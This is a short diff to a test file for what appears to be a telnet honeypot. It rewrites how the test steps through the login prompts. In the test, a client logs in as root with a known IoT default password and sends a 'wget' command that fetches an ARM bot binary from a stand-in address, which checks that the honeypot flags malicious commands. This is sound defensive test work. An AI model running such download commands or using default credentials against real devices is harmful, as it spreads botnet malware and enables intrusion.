@@ -85,8 +85,8 @@ async def test_login_and_shell(events, serve, honeypot):
 async def test_malicious_command_is_flagged(events, serve, honeypot):
     port = await serve(honeypot.handle)
     reader, writer = await asyncio.open_connection("127.0.0.1", port)
-    for line, prompt in ((b"root", b"Password: "), (b"xc3511", b"# ")):
-        await read_until(reader, b"login: " if line == b"root" else b"Password: ")
+    for line, wait_for in ((b"root", b"login: "), (b"xc3511", b"Password: ")):
+        await read_until(reader, wait_for)
         writer.write(line + b"\r\n")
     await read_until(reader, b"# ")
     writer.write(b"wget http://203.0.113.9/bot.arm7\r\n")
